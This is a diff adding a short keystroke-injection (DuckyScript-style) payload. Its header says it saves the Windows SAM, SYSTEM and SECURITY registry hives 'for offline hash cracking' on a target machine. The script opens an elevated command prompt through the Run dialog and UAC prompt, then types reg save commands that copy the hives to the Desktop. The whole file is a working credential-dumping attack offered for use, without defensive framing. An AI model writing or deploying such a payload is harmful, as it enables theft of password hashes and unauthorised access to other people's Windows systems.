@@ -1,0 +1,17 @@
+REM TITLE: Saves the SAM, SYSTEM and SECURITY registry hives to the Desktop for offline hash cracking
+REM OS: Windows 10/11
+REM RISK: medium - copies local data
+REM REQUIRES: admin: click Yes on UAC, Run dialog + cmd
+REM USAGE: arm + run on the target; click Yes on UAC
+DELAY 700
+GUI r
+DELAY 800
+STRING cmd
+CTRL SHIFT ENTER
+DELAY 1600
+LEFT
+ENTER
+DELAY 1800
+STRINGLN reg save HKLM\SAM "%USERPROFILE%\Desktop\sam.hive" /y
+STRINGLN reg save HKLM\SYSTEM "%USERPROFILE%\Desktop\system.hive" /y
+STRINGLN reg save HKLM\SECURITY "%USERPROFILE%\Desktop\security.hive" /y
